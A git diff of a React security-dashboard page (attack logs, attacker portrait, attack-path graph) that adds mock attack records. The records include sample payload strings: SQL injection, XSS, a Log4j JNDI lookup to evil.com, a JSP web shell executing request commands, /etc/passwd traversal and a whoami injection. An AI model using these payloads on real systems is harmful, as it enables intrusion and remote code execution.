@@ -1,7 +1,7 @@
 // 1. 引入
 import React, { useState, useEffect, useMemo, useCallback, useRef } from 'react';
-import { Card, Table, Button, Space, Form, Row, Col, Modal, message, Typography, Tag, Drawer, Input, InputNumber, Radio, Empty, Tabs, Descriptions } from 'antd';
-import { StarOutlined, StarFilled, SearchOutlined, ReloadOutlined, SaveOutlined, ExportOutlined, DeleteOutlined, PlusOutlined, MinusOutlined } from '@ant-design/icons';
+import { Card, Table, Button, Space, Form, Row, Col, Modal, message, Typography, Tag, Drawer, Input, InputNumber, Radio, Empty, Tabs } from 'antd';
+import { StarOutlined, StarFilled, SearchOutlined, ReloadOutlined, SaveOutlined, ExportOutlined, DeleteOutlined, PlusOutlined, MinusOutlined, FullscreenOutlined, FullscreenExitOutlined } from '@ant-design/icons';
 import dayjs from 'dayjs';
 import AttackTrendCard from '@/components/AttackTrendCard';
 import LabelSelect from '@/components/LabelSelect';
@@ -10,8 +10,9 @@ import LabelCascader from '@/components/LabelCascader';
 import { US, CN, GB, FR, DE } from 'country-flag-icons/react/3x2';
 import AttackPathVisualization from '@/components/AttackPathVisualization';
 import { useAuthSimulation } from '@/contexts/AuthSimulationContext';
-import { ReactFlow, Background, Controls, Handle, Position, MarkerType, Node, Edge } from '@xyflow/react';
+import { ReactFlow, Background, Controls, ControlButton, Handle, Position, MarkerType, Node as FlowNode, Edge } from '@xyflow/react';
 import '@xyflow/react/dist/style.css';
+import { RiAedFill } from '@remixicon/react';
 
 // 攻击者画像样式
 const attackPortraitStyles = `
@@ -44,7 +45,7 @@ const AttackPortraitNode: React.FC<{ data: any }> = ({ data }) => {
     if (isActivityNode) {
         nodeWidth = '960px';
     } else if (isLargeNode) {
-        nodeWidth = '600px';
+        nodeWidth = '960px';
     } else if (isSubChild) {
         nodeWidth = '300px';
     } else if (isChild) {
@@ -158,9 +159,10 @@ const nodeTypes = {
 // 定义筛选条件的类型
 interface FilterValues {
     intelType?: string;  // 威胁类型
-    threatLevel?: string; // 威胁等级
+    threatLevel?: string; // 告警分级
     intelSource?: string; // 命中情报源
     action?: string;      // 处理动作
+    alertLevel?: string;  // 告警分类
     attackIp?: string;    // 攻击IP
     targetIp?: string;    // 被攻击IP
     location?: string[];   // 归属地
@@ -180,6 +182,7 @@ interface SavedFilter {
 interface AttackLog {
     key: string;
     lastAttackTime: string;  // 最近攻击时间
+    firstAttackTime?: string; // 首次攻击时间
     attackIp: string;        // 攻击IP
     location: string;        // 归属地
     targetIp: string;        // 被攻击IP
@@ -211,6 +214,7 @@ interface AttackLog {
         };
         body: {
             payload: string;
+            highlight?: string;
             size: string;
             type: string;
             timestamp: string;
@@ -348,25 +352,29 @@ const generateMockData = (): AttackLog[] => {
     ];
 
     // 生成聚合后的攻击记录
-    return Array.from({ length: 50 }, (_, index) => ({
-        key: String(index + 1),
-        lastAttackTime: dayjs().subtract(getRandomNumber(0, 72), 'hour').format('YYYY-MM-DD HH:mm:ss'),
-        attackIp: getRandomIp(),
-        location: getRandomItem(MOCK_DATA_CONFIG.locations),
-        targetIp: `192.168.${getRandomNumber(0, 255)}.${getRandomNumber(0, 255)}`,
-        intelType: getRandomItem(MOCK_DATA_CONFIG.intelTypes),
-        threatLevel: getRandomItem(MOCK_DATA_CONFIG.threatLevels),
-        action: getRandomItem(MOCK_DATA_CONFIG.actions),
-        alertLevel: getRandomItem(['线索', '事件']) as '线索' | '事件',
-        intelSource: getRandomItem(MOCK_DATA_CONFIG.intelSources),
-        attackCount: getRandomNumber(1, 500),  // 攻击次数
-        attackStatus: getRandomItem(['攻击成功', '攻击失败']) as '攻击成功' | '攻击失败',
-        tags: Array.from({ length: Math.floor(Math.random() * 10) + 5 }, () => getRandomItem(['挖矿', 'C2', '僵尸网络', '高危', '境外IP', '恶意软件', 'APT', '爬虫', '扫描器', '暴力破解', '漏洞利用', '后门', '特洛伊木马', '勒索软件', '间谍软件', 'DDoS', '网络钓鱼', '社交工程'])),
-        // 详情需要的额外字段
-        targetPort: String(getRandomNumber(0, 65535)),
-        lastAttackUnit: maskOrganizationName(getRandomItem(organizations)),
-        requestInfo: {
-            protocol: ['http', 'https', 'dns', 'tcp', 'udp'][Math.floor(Math.random() * 5)],
+    return Array.from({ length: 50 }, (_, index) => {
+        const lastAttackHoursAgo = getRandomNumber(0, 72);
+        const firstAttackDaysAgo = getRandomNumber(7, 90);
+        return {
+            key: String(index + 1),
+            lastAttackTime: dayjs().subtract(lastAttackHoursAgo, 'hour').format('YYYY-MM-DD HH:mm:ss'),
+            firstAttackTime: dayjs().subtract(firstAttackDaysAgo, 'day').format('YYYY-MM-DD HH:mm:ss'),
+            attackIp: getRandomIp(),
+            location: getRandomItem(MOCK_DATA_CONFIG.locations),
+            targetIp: `192.168.${getRandomNumber(0, 255)}.${getRandomNumber(0, 255)}`,
+            intelType: getRandomItem(MOCK_DATA_CONFIG.intelTypes),
+            threatLevel: getRandomItem(MOCK_DATA_CONFIG.threatLevels),
+            action: getRandomItem(MOCK_DATA_CONFIG.actions),
+            alertLevel: getRandomItem(['线索', '事件']) as '线索' | '事件',
+            intelSource: getRandomItem(MOCK_DATA_CONFIG.intelSources),
+            attackCount: getRandomNumber(1, 500),  // 攻击次数
+            attackStatus: getRandomItem(['攻击成功', '攻击失败']) as '攻击成功' | '攻击失败',
+            tags: Array.from({ length: Math.floor(Math.random() * 10) + 5 }, () => getRandomItem(['挖矿', 'C2', '僵尸网络', '高危', '境外IP', '恶意软件', 'APT', '爬虫', '扫描器', '暴力破解', '漏洞利用', '后门', '特洛伊木马', '勒索软件', '间谍软件', 'DDoS', '网络钓鱼', '社交工程'])),
+            // 详情需要的额外字段
+            targetPort: String(getRandomNumber(0, 65535)),
+            lastAttackUnit: maskOrganizationName(getRandomItem(organizations)),
+            requestInfo: {
+            protocol: ['http', 'https'][Math.floor(Math.random() * 2)],
             url: `example.com/api/endpoint/${Math.floor(Math.random() * 1000)}`,
             dnsName: `subdomain${Math.floor(Math.random() * 100)}.example.com`,
             method: ['GET', 'POST', 'PUT', 'DELETE'][Math.floor(Math.random() * 4)],
@@ -380,12 +388,35 @@ const generateMockData = (): AttackLog[] => {
                 'Accept-Encoding': 'gzip, deflate, br',
                 'Accept-Language': 'zh-CN,zh;q=0.9,en;q=0.8',
             },
-            body: {
-                payload: 'Base64编码的请求内容...',
-                size: Math.floor(Math.random() * 1000) + 'bytes',
-                type: ['SQL注入', 'XSS攻击', '命令注入', 'WebShell'][Math.floor(Math.random() * 4)],
-                timestamp: new Date().toISOString()
-            }
+            body: (() => {
+                const attackType = ['SQL注入', 'XSS攻击', '命令注入', 'WebShell'][Math.floor(Math.random() * 4)];
+                const payloads: { [key: string]: { full: string; highlight: string } } = {
+                    'SQL注入': {
+                        full: `POST /api/user/login HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: application/x-www-form-urlencoded\n\nusername=admin' OR '1'='1&password=test`,
+                        highlight: `' OR '1'='1`
+                    },
+                    'XSS攻击': {
+                        full: `GET /search?q=<script>alert('XSS')</script> HTTP/1.1\nHost: ${getRandomIp()}\nUser-Agent: Mozilla/5.0`,
+                        highlight: `<script>alert('XSS')</script>`
+                    },
+                    '命令注入': {
+                        full: `POST /ui/sfpagent/vmware-log4j-jndi.jsp HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: application/x-www-form-urlencoded\n\ncmd=\${jndi:ldap://evil.com/exploit}`,
+                        highlight: `\${jndi:ldap://evil.com/exploit}`
+                    },
+                    'WebShell': {
+                        full: `POST /upload/file HTTP/1.1\nHost: ${getRandomIp()}\nContent-Type: multipart/form-data\n\nfilename="shell.jsp"\n<%Runtime.getRuntime().exec(request.getParameter("cmd"));%>`,
+                        highlight: `<%Runtime.getRuntime().exec(request.getParameter("cmd"));%>`
+                    }
+                };
+                const selectedPayload = payloads[attackType];
+                return {
+                    payload: selectedPayload.full,
+                    highlight: selectedPayload.highlight,
+                    size: Math.floor(Math.random() * 1000) + 'bytes',
+                    type: attackType,
+                    timestamp: new Date().toISOString()
+                };
+            })()
         },
         responseInfo: {
             headers: {
@@ -410,13 +441,15 @@ const generateMockData = (): AttackLog[] => {
             attackFeatures: ['特征1：异常字符串', '特征2：恶意代码片段', '特征3：非法请求参数'][Math.floor(Math.random() * 3)],
             aiDetection: Math.random() < 0.5 ? 'hit' : 'miss' as 'hit' | 'miss'
         }
-    }));
+    };
+    });
 };
 
 const FILTER_OPTIONS = {
     intelType: MOCK_DATA_CONFIG.intelTypes,
     threatLevel: MOCK_DATA_CONFIG.threatLevels,
     action: MOCK_DATA_CONFIG.actions,
+    alertLevel: ['全部', '线索', '事件'],
     intelSource: MOCK_DATA_CONFIG.intelSources,
 };
 
@@ -467,6 +500,12 @@ const AttackLogs: React.FC = () => {
     // 攻击者画像状态
     const [portraitExpandedNodes, setPortraitExpandedNodes] = useState<Set<string>>(new Set());
     const [portraitExpandedSubNodes, setPortraitExpandedSubNodes] = useState<Set<string>>(new Set());
+
+    // 全屏状态
+    const [fullscreenModal, setFullscreenModal] = useState<{ open: boolean; type: 'portrait' | 'evidence' | null }>({
+        open: false,
+        type: null
+    });
 
     // 攻击者画像mock数据
     const attackPortraitMockData = useMemo(() => ({
@@ -620,7 +659,7 @@ const AttackLogs: React.FC = () => {
         nodes.push({
             id: 'ip',
             type: 'attackPortraitNode',
-            position: { x: -300, y: IP_Y },
+            position: { x: -480, y: IP_Y },
             data: {
                 isLarge: true,
                 label: (
@@ -629,17 +668,13 @@ const AttackLogs: React.FC = () => {
                             <img src="/images/huaxiang.png" alt="" style={{ width: '24px', height: '24px' }} />
                             <span>{currentAttackIp}</span>
                         </div>
-                        <div style={{ display: 'flex', gap: '20px', color: '#999' }}>
-                            <div style={{ flex: 1 }}>
-                                <div style={{ fontSize: '12px', marginBottom: '4px', textAlign: 'left' }}>首次攻击时间：2025-01-23</div>
-                                <div style={{ fontSize: '12px', marginBottom: '4px', textAlign: 'left' }}>最近攻击时间：2026-01-03</div>
-                                <div style={{ fontSize: '12px', textAlign: 'left' }}>关联APT组织：海莲花</div>
-                            </div>
-                            <div style={{ flex: 1 }}>
-                                <div style={{ fontSize: '12px', marginBottom: '4px', textAlign: 'left' }}>资产类型：云计算基础设施</div>
-                                <div style={{ fontSize: '12px', marginBottom: '4px', textAlign: 'left' }}>地理位置：中国 福建 福州</div>
-                                <div style={{ fontSize: '12px', textAlign: 'left' }}>运营商：阿里云</div>
-                            </div>
+                        <div style={{ display: 'grid', gridTemplateColumns: 'repeat(3, 1fr)', gap: '8px 20px', color: '#999' }}>
+                            <div style={{ fontSize: '12px', textAlign: 'left' }}>首次攻击时间：2025-01-23</div>
+                            <div style={{ fontSize: '12px', textAlign: 'left' }}>最近攻击时间：2026-01-03</div>
+                            <div style={{ fontSize: '12px', textAlign: 'left' }}>关联APT组织：海莲花</div>
+                            <div style={{ fontSize: '12px', textAlign: 'left' }}>资产类型：云计算基础设施</div>
+                            <div style={{ fontSize: '12px', textAlign: 'left' }}>地理位置：中国 福建 福州</div>
+                            <div style={{ fontSize: '12px', textAlign: 'left' }}>运营商：阿里云</div>
                         </div>
                     </div>
                 )
@@ -927,7 +962,7 @@ const AttackLogs: React.FC = () => {
         return { attackNodes: nodes, attackEdges: edges };
     }, [portraitExpandedNodes, portraitExpandedSubNodes, attackPortraitMockData, selectedLog]);
 
-    const [expandedNodes, setExpandedNodes] = useState<Set<string>>(new Set(['clues-parent', 'events-parent']));
+    const [expandedNodes, setExpandedNodes] = useState<Set<string>>(new Set(['current-attack', 'other-attacks']));
 
     // 切换节点展开/折叠状态
     const toggleNode = useCallback((nodeId: string) => {
@@ -944,38 +979,51 @@ const AttackLogs: React.FC = () => {
 
     // 生成 ReactFlow 节点和边
     const getFlowData = useCallback((customIp?: string) => {
-        const nodes: Node[] = [];
+        const nodes: FlowNode[] = [];
         const edges: Edge[] = [];
 
-        // 第二层：攻击线索和攻击事件
-        const cluesData = [
-            { name: '命令注入', count: 1 },
-            { name: 'SQL注入', count: 1 },
-            { name: '反序列化漏洞', count: 1 },
-        ];
+        const nodeSpacing = 100; // 增加节点间距
+        const payloadSpacing = 150; // payload之间的间距，确保卡片不重叠
 
-        const eventsData = [
-            { name: 'WebShell攻击', count: 8 },
-            { name: '主机失陷', count: 5 },
-        ];
-
-        const nodeSpacing = 70;
-
-        // 计算攻击线索子节点的Y坐标和中点
-        const cluesStartY = 20;
-        const cluesChildrenYs = cluesData.map((_, index) => cluesStartY + index * nodeSpacing);
-        const cluesParentY = (cluesChildrenYs[0] + cluesChildrenYs[cluesChildrenYs.length - 1]) / 2;
-
-        // 计算攻击事件子节点的Y坐标和中点
-        const eventsStartY = 260;
-        const eventsChildrenYs = eventsData.map((_, index) => eventsStartY + index * nodeSpacing);
-        const eventsParentY = (eventsChildrenYs[0] + eventsChildrenYs[eventsChildrenYs.length - 1]) / 2;
-
-        // 计算攻击IP的Y坐标（攻击线索和攻击事件的中点）
-        const attackIpY = (cluesParentY + eventsParentY) / 2;
-
-        // 第一层：攻击IP节点
+        // 第一层：攻击IP
         const attackIp = customIp || selectedLog?.attackIp || '未知IP';
+
+        // 威胁类型数据
+        const threatTypes = [
+            { name: 'SQL注入', payload: `id=1' OR '1'='1`, highlight: `' OR '1'='1` },
+            { name: 'XSS攻击', payload: `<script>alert('XSS')</script>`, highlight: `<script>alert('XSS')</script>` },
+            { name: 'WebShell', payload: `<%Runtime.getRuntime().exec("cmd");%>`, highlight: `Runtime.getRuntime().exec("cmd")` },
+            { name: '文件包含', payload: `file=../../../../etc/passwd`, highlight: `../../../../etc/passwd` },
+        ];
+
+        // 其他攻击的IP数据
+        const otherIps = [
+            { ip: '103.56.200.30', count: 3 },
+            { ip: '45.128.10.50', count: 2 },
+            { ip: '192.168.2.100', count: 4 },
+        ];
+
+        // 计算本次攻击分支的高度
+        let currentAttackHeight = 0;
+        if (expandedNodes.has('current-attack')) {
+            if (expandedNodes.has('current-threat-type')) {
+                if (expandedNodes.has('current-target-ip')) {
+                    currentAttackHeight = 2 * payloadSpacing; // 2个payload
+                } else {
+                    currentAttackHeight = 0; // 只有IP节点
+                }
+            } else {
+                currentAttackHeight = 0; // 只有威胁类型节点
+            }
+        }
+
+
+        // 第二层位置计算
+        const currentAttackY = 100;
+        const otherAttacksY = currentAttackY + Math.max(currentAttackHeight, 100) + 150;
+        const attackIpY = (currentAttackY + otherAttacksY) / 2;
+
+        // 第一层：攻击IP
         nodes.push({
             id: 'attack-ip',
             type: 'expandable',
@@ -988,203 +1036,308 @@ const AttackLogs: React.FC = () => {
             },
         });
 
-        // 攻击线索节点（父节点居中于子节点）
+        // ===== 本次攻击分支 =====
         nodes.push({
-            id: 'clues-parent',
+            id: 'current-attack',
             type: 'expandable',
-            position: { x: 300, y: cluesParentY },
+            position: { x: 300, y: currentAttackY },
             data: {
-                label: `攻击线索 (${cluesData.length})`,
+                label: '本次攻击',
                 level: 1,
-                isExpanded: expandedNodes.has('clues-parent'),
-                children: cluesData,
-                onToggle: () => toggleNode('clues-parent'),
+                isExpanded: expandedNodes.has('current-attack'),
+                children: [{ id: 'current' }],
+                onToggle: () => toggleNode('current-attack'),
             },
         });
 
         edges.push({
-            id: 'e-attack-clues',
+            id: 'e-attack-current',
             source: 'attack-ip',
-            target: 'clues-parent',
+            target: 'current-attack',
             animated: true,
         });
 
-        // 如果攻击线索展开，显示子节点
-        if (expandedNodes.has('clues-parent')) {
-            cluesData.forEach((clue, index) => {
-                const nodeId = `clue-${index}`;
-                // 特殊处理"命令注入" (index === 0)
-                const hasChildren = index === 0;
+        // 本次攻击展开：被攻击IP
+        if (expandedNodes.has('current-attack')) {
+            const targetIp = selectedLog?.targetIp || '未知IP';
+            const threatType = selectedLog?.intelType || '未知威胁类型';
 
+            nodes.push({
+                id: 'current-target-ip',
+                type: 'expandable',
+                position: { x: 600, y: currentAttackY },
+                data: {
+                    label: targetIp,
+                    level: 2,
+                    isExpanded: expandedNodes.has('current-target-ip'),
+                    children: [{ id: 'threat-type' }],
+                    onToggle: () => toggleNode('current-target-ip'),
+                },
+            });
+
+            edges.push({
+                id: 'e-current-target',
+                source: 'current-attack',
+                target: 'current-target-ip',
+                animated: true,
+            });
+
+            // 被攻击IP展开：威胁类型
+            if (expandedNodes.has('current-target-ip')) {
                 nodes.push({
-                    id: nodeId,
+                    id: 'current-threat-type',
                     type: 'expandable',
-                    position: { x: 600, y: cluesChildrenYs[index] },
+                    position: { x: 900, y: currentAttackY },
                     data: {
-                        label: `${clue.name} (${clue.count})`,
-                        level: 2,
-                        isExpanded: expandedNodes.has(nodeId),
-                        children: hasChildren ? [{ id: 'child' }] : [],
-                        onToggle: () => toggleNode(nodeId),
+                        label: `${threatType}（2）`,
+                        level: 3,
+                        isExpanded: expandedNodes.has('current-threat-type'),
+                        children: [{ id: 'payload1' }, { id: 'payload2' }],
+                        onToggle: () => toggleNode('current-threat-type'),
                     },
                 });
 
                 edges.push({
-                    id: `e-clues-${index}`,
-                    source: 'clues-parent',
-                    target: nodeId,
+                    id: 'e-target-threat',
+                    source: 'current-target-ip',
+                    target: 'current-threat-type',
                     animated: true,
                 });
 
-                // 扩展逻辑：命令注入 -> IP -> 漏洞 & Payload
-                if (hasChildren && expandedNodes.has(nodeId)) {
-                    // IP 节点
-                    const ipNodeId = `${nodeId}-ip`;
+                // 威胁类型展开：2个Payload
+                if (expandedNodes.has('current-threat-type')) {
+                    const payload1Y = currentAttackY - payloadSpacing / 2;
+                    const payload2Y = currentAttackY + payloadSpacing / 2;
+
+                    // Payload 1
+                    const payload1Text = `cmd=\${jndi:ldap://evil.com/exploit}`;
+                    const highlight1 = `\${jndi:ldap://evil.com/exploit}`;
+                    const parts1 = payload1Text.split(highlight1);
+
+                    const payload1Label = (
+                        <div style={{ textAlign: 'left', minWidth: '200px' }}>
+                            <div style={{ fontWeight: 'bold', marginBottom: '8px', borderBottom: '1px solid #eee', paddingBottom: '4px' }}>
+                                {threatType}: 漏洞利用CVE-2021-22005
+                            </div>
+                            <div style={{ fontFamily: 'monospace', fontSize: '12px', wordBreak: 'break-all' }}>
+                                <div style={{ color: '#666', marginBottom: '2px' }}>Payload:</div>
+                                {parts1[0]}
+                                <span style={{ backgroundColor: '#fff566', color: '#000', padding: '0 2px' }}>{highlight1}</span>
+                                {parts1[1]}
+                            </div>
+                        </div>
+                    );
+
                     nodes.push({
-                        id: ipNodeId,
+                        id: 'current-payload-1',
                         type: 'expandable',
-                        position: { x: 900, y: cluesChildrenYs[index] },
+                        position: { x: 1200, y: payload1Y },
                         data: {
-                            label: '192.168.1.100（2）',
-                            level: 3,
-                            isExpanded: expandedNodes.has(ipNodeId),
-                            children: [{ id: 'vuln-payload' }, { id: 'sibling-node' }], // 两个子节点
-                            onToggle: () => toggleNode(ipNodeId),
+                            label: payload1Label,
+                            level: 4,
+                            isExpanded: false,
+                            children: [],
                         },
                     });
 
                     edges.push({
-                        id: `e-${nodeId}-ip`,
-                        source: nodeId,
-                        target: ipNodeId,
+                        id: 'e-target-payload1',
+                        source: 'current-target-ip',
+                        target: 'current-payload-1',
+                        type: 'smoothstep',
                         animated: true,
                     });
 
-                    // 展开IP节点显示两个同级子节点
-                    if (expandedNodes.has(ipNodeId)) {
-                        // 1. 漏洞 & Payload 节点 (上移一点以避免重叠)
-                        const infoNodeId = `${ipNodeId}-info`;
-                        const payloadText = "cmd=${jndi:ldap://evil.com/exploit}";
-                        const highlight = "${jndi:ldap://evil.com/exploit}";
-                        const parts = payloadText.split(highlight);
+                    // Payload 2
+                    const payload2Text = `command=test%20%26%26%20whoami%26%26%20echo%20%22vulnerable%22`;
+                    const highlight2 = `whoami%26%26%20echo%20%22vulnerable%22`;
+                    const parts2 = payload2Text.split(highlight2);
 
-                        const mergedLabel = (
-                            <div style={{ textAlign: 'left', minWidth: '200px' }}>
-                                <div style={{ fontWeight: 'bold', marginBottom: '8px', borderBottom: '1px solid #eee', paddingBottom: '4px' }}>
-                                    命令注入: 漏洞利用CVE-2021-22005
-                                </div>
-                                <div style={{ fontFamily: 'monospace', fontSize: '12px', wordBreak: 'break-all' }}>
-                                    <div style={{ color: '#666', marginBottom: '2px' }}>Payload:</div>
-                                    {parts[0]}
-                                    <span style={{ backgroundColor: '#fff566', color: '#000', padding: '0 2px' }}>{highlight}</span>
-                                    {parts[1]}
-                                </div>
+                    const payload2Label = (
+                        <div style={{ textAlign: 'left', minWidth: '200px' }}>
+                            <div style={{ fontWeight: 'bold', marginBottom: '8px', borderBottom: '1px solid #eee', paddingBottom: '4px' }}>
+                                {threatType}: 请求中包含高危OS命令下载与网络请求特征,如:wget,ping,curl
                             </div>
-                        );
-
-                        nodes.push({
-                            id: infoNodeId,
-                            type: 'expandable',
-                            position: { x: 1200, y: cluesChildrenYs[index] - 90 }, // Y轴向上偏移调整，使连线居中
-                            data: {
-                                label: mergedLabel,
-                                level: 3,
-                                isExpanded: false,
-                                children: [],
-                            },
-                        });
-
-                        edges.push({
-                            id: `e-${ipNodeId}-info`,
-                            source: ipNodeId,
-                            target: infoNodeId,
-                            type: 'smoothstep', // 使用 smoothstep 确保横平竖直
-                            animated: true,
-                        });
-
-                        // 2. 新增的同级节点 (下移一点) - 异常行为
-                        const siblingNodeId = `${ipNodeId}-sibling`;
-
-                        const fileUploadLabel = (
-                            <div style={{ textAlign: 'left', minWidth: '200px' }}>
-                                <div style={{ fontWeight: 'bold', marginBottom: '8px', borderBottom: '1px solid #eee', paddingBottom: '4px' }}>
-                                    命令注入: 请求中包含高危OS命令下载与网络请求特征,如:wget,ping,curl
-                                </div>
-                                <div style={{ fontFamily: 'monospace', fontSize: '12px', wordBreak: 'break-all' }}>
-                                    <div style={{ color: '#666', marginBottom: '2px' }}>Payload:</div>
-                                    command=test%20%26%26%20
-                                    <span style={{ backgroundColor: '#fff556', color: '#000', padding: '0 2px' }}>whoami%26%26%20echo%20%22vulnerable%22</span>
-                                </div>
+                            <div style={{ fontFamily: 'monospace', fontSize: '12px', wordBreak: 'break-all' }}>
+                                <div style={{ color: '#666', marginBottom: '2px' }}>Payload:</div>
+                                {parts2[0]}
+                                <span style={{ backgroundColor: '#fff566', color: '#000', padding: '0 2px' }}>{highlight2}</span>
                             </div>
-                        );
+                        </div>
+                    );
 
-                        nodes.push({
-                            id: siblingNodeId,
-                            type: 'expandable',
-                            position: { x: 1200, y: cluesChildrenYs[index] + 30 }, // Y轴向下偏移调整，使连线居中
-                            data: {
-                                label: fileUploadLabel,
-                                level: 3,
-                                isExpanded: false,
-                                children: [],
-                            },
-                        });
-                        edges.push({
-                            id: `e-${ipNodeId}-sibling`,
-                            source: ipNodeId,
-                            target: siblingNodeId,
-                            type: 'smoothstep', // 使用 smoothstep 确保横平竖直
-                            animated: true,
-                        });
-                    }
+                    nodes.push({
+                        id: 'current-payload-2',
+                        type: 'expandable',
+                        position: { x: 1200, y: payload2Y },
+                        data: {
+                            label: payload2Label,
+                            level: 4,
+                            isExpanded: false,
+                            children: [],
+                        },
+                    });
+
+                    edges.push({
+                        id: 'e-target-payload2',
+                        source: 'current-target-ip',
+                        target: 'current-payload-2',
+                        type: 'smoothstep',
+                        animated: true,
+                    });
                 }
-            });
+            }
         }
 
-        // 攻击事件节点（父节点居中于子节点）
+        // ===== 其他攻击分支 =====
         nodes.push({
-            id: 'events-parent',
+            id: 'other-attacks',
             type: 'expandable',
-            position: { x: 300, y: eventsParentY },
+            position: { x: 300, y: otherAttacksY },
             data: {
-                label: `攻击事件 (${eventsData.length})`,
+                label: '其他攻击',
                 level: 1,
-                isExpanded: expandedNodes.has('events-parent'),
-                children: eventsData,
-                onToggle: () => toggleNode('events-parent'),
+                isExpanded: expandedNodes.has('other-attacks'),
+                children: [{ id: 'other1' }, { id: 'other2' }, { id: 'other3' }],
+                onToggle: () => toggleNode('other-attacks'),
             },
         });
 
         edges.push({
-            id: 'e-attack-events',
+            id: 'e-attack-other',
             source: 'attack-ip',
-            target: 'events-parent',
+            target: 'other-attacks',
             animated: true,
         });
 
-        // 如果攻击事件展开，显示子节点
-        if (expandedNodes.has('events-parent')) {
-            eventsData.forEach((event, index) => {
-                const isWebShell = event.name === 'WebShell攻击';
+        // 其他攻击展开：多个IP
+        if (expandedNodes.has('other-attacks')) {
+            // 先计算所有展开的威胁类型节点
+            let currentY = otherAttacksY;
+            const ipStartYPositions: number[] = [];
+
+            // 第一遍：计算每个IP分支需要的空间
+            otherIps.forEach((ipData, ipIndex) => {
+                const ipNodeId = `other-ip-${ipIndex}`;
+                const isIpExpanded = expandedNodes.has(ipNodeId);
+
+                if (isIpExpanded) {
+                    // 计算该IP下所有威胁类型需要的总高度
+                    const threatCount = ipData.count;
+                    const branchHeight = (threatCount - 1) * nodeSpacing;
+                    ipStartYPositions.push(currentY - branchHeight / 2);
+                    currentY += branchHeight + nodeSpacing; // 添加分支间距
+                } else {
+                    ipStartYPositions.push(currentY);
+                    currentY += nodeSpacing;
+                }
+            });
+
+            // 计算其他攻击节点应该居中的位置
+            const firstIpY = ipStartYPositions[0];
+            const lastIpY = ipStartYPositions[ipStartYPositions.length - 1];
+            const otherAttacksCenterY = (firstIpY + lastIpY) / 2;
+
+            // 更新其他攻击节点的位置
+            const otherAttacksNode = nodes.find(n => n.id === 'other-attacks');
+            if (otherAttacksNode) {
+                otherAttacksNode.position.y = otherAttacksCenterY;
+            }
+
+            // 第二遍：创建IP节点和子节点
+            otherIps.forEach((ipData, ipIndex) => {
+                const ipNodeId = `other-ip-${ipIndex}`;
+                const ipY = ipStartYPositions[ipIndex];
+
                 nodes.push({
-                    id: `event-${index}`,
+                    id: ipNodeId,
                     type: 'expandable',
-                    position: { x: 600, y: eventsChildrenYs[index] },
+                    position: { x: 600, y: ipY },
                     data: {
-                        label: `${event.name} (${event.count})`,
+                        label: `${ipData.ip}（${ipData.count}）`,
                         level: 2,
-                        bgColor: isWebShell ? '#f0f0f0' : '#fff',
-                        isExpanded: false,
-                        children: [],
+                        isExpanded: expandedNodes.has(ipNodeId),
+                        children: Array(ipData.count).fill({ id: 'threat' }),
+                        onToggle: () => toggleNode(ipNodeId),
                     },
                 });
 
                 edges.push({
-                    id: `e-events-${index}`,
-                    source: 'events-parent',
-                    target: `event-${index}`,
+                    id: `e-other-${ipNodeId}`,
+                    source: 'other-attacks',
+                    target: ipNodeId,
                     animated: true,
                 });
+
+                // IP展开：威胁类型
+                if (expandedNodes.has(ipNodeId)) {
+                    const threatCount = ipData.count;
+                    const threatsStartY = ipY - (threatCount - 1) * nodeSpacing / 2;
+
+                    for (let i = 0; i < threatCount; i++) {
+                        const threat = threatTypes[i % threatTypes.length];
+                        const threatY = threatsStartY + i * nodeSpacing;
+                        const threatNodeId = `${ipNodeId}-threat-${i}`;
+
+                        nodes.push({
+                            id: threatNodeId,
+                            type: 'expandable',
+                            position: { x: 900, y: threatY },
+                            data: {
+                                label: threat.name,
+                                level: 3,
+                                isExpanded: expandedNodes.has(threatNodeId),
+                                children: [{ id: 'payload' }],
+                                onToggle: () => toggleNode(threatNodeId),
+                            },
+                        });
+
+                        edges.push({
+                            id: `e-${ipNodeId}-${threatNodeId}`,
+                            source: ipNodeId,
+                            target: threatNodeId,
+                            animated: true,
+                        });
+
+                        // 威胁类型展开：Payload
+                        if (expandedNodes.has(threatNodeId)) {
+                            const parts = threat.payload.split(threat.highlight);
+                            const payloadLabel = (
+                                <div style={{ textAlign: 'left', minWidth: '200px' }}>
+                                    <div style={{ fontWeight: 'bold', marginBottom: '8px', borderBottom: '1px solid #eee', paddingBottom: '4px' }}>
+                                        {threat.name}: 攻击特征检测
+                                    </div>
+                                    <div style={{ fontFamily: 'monospace', fontSize: '12px', wordBreak: 'break-all' }}>
+                                        <div style={{ color: '#666', marginBottom: '2px' }}>Payload:</div>
+                                        {parts[0]}
+                                        <span style={{ backgroundColor: '#fff566', color: '#000', padding: '0 2px' }}>{threat.highlight}</span>
+                                        {parts[1] || ''}
+                                    </div>
+                                </div>
+                            );
+
+                            nodes.push({
+                                id: `${threatNodeId}-payload`,
+                                type: 'expandable',
+                                position: { x: 1200, y: threatY },
+                                data: {
+                                    label: payloadLabel,
+                                    level: 4,
+                                    isExpanded: false,
+                                    children: [],
+                                },
+                            });
+
+                            edges.push({
+                                id: `e-${threatNodeId}-payload`,
+                                source: threatNodeId,
+                                target: `${threatNodeId}-payload`,
+                                type: 'smoothstep',
+                                animated: true,
+                            });
+                        }
+                    }
+                }
             });
         }
 
@@ -1286,6 +1439,8 @@ const AttackLogs: React.FC = () => {
                 const matchesFilter = (key: keyof FilterValues) => {
                     if (key === 'attackCountMin' || key === 'attackCountMax') return true; // 已单独处理
                     if (!filterValues[key]) return true;
+                    // 告警分类的"全部"选项不过滤
+                    if (key === 'alertLevel' && filterValues[key] === '全部') return true;
                     if (Array.isArray(filterValues[key])) {
                         return (filterValues[key] as string[]).includes(item[key]);
                     }
@@ -1343,6 +1498,12 @@ const AttackLogs: React.FC = () => {
             </div>
         );
 
+        const levelConfig = {
+            '高危': { color: '#f5222d', label: '高' },
+            '中危': { color: '#faad14', label: '中' },
+            '低危': { color: '#52c41a', label: '低' },
+        };
+
         return [
             {
                 title: '最近攻击时间',
@@ -1351,20 +1512,21 @@ const AttackLogs: React.FC = () => {
                 sorter: (a: AttackLog, b: AttackLog) => dayjs(a.lastAttackTime).unix() - dayjs(b.lastAttackTime).unix(),
             },
             {
-                title: '威胁等级',
+                title: '告警分级',
                 dataIndex: 'threatLevel',
-                width: 100,
+                width: 120,
                 sorter: (a: AttackLog, b: AttackLog) => {
-                    const levelOrder = { '高危': 3, '中危': 2, '低危': 1 };
